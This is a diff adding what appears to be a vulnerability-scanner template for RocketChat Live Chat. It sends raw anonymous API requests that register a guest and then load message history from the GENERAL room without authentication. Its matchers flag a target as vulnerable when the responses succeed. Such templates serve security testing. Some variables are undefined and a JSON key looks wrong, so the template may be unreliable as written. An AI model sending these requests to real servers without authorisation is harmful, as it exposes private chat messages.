@@ -1,0 +1,47 @@
+id: rocketchat-unauth-access
+info:
+  name: RocketChat Live Chat - Unauthenticated Read Access
+  severity: high
+  tags:
+  - rocketchat
+  - unauth
+  - vuln
+requests:
+- raw:
+  - 'POST /api/v1/method.callAnon/cve_exploit HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{BaseURL}}
+
+    Content-Type: application/json
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    {"message":"{\"msg\":\"method\",\"method\":\"livechat:registerGuest\",\"params\":[{\"token\":\"{{value}}\",\"name\":\"cve-2020-{{value}}\",\"email\":\"{{user_email}}\"}],\"id\":\"123\"}"}
+
+    '
+  - 'POST /api/v1/method.callAnon/cve_exploit HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{BaseURL}}
+
+    Content-Type: application/json
+
+
+    {"message":"{\"msg\":\"method\",\"method\":\"livechat:loadHistory\",\"params\":[{\"token\":\"{{value}}\",\"rid\":\"GENERAL\"}],\"msg\":\"123\"}"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"{\"msg\":\"result\",\"result\":{\"messages\"'
+    - '"success":true'
+  - type: status
+    status:
+    - 200
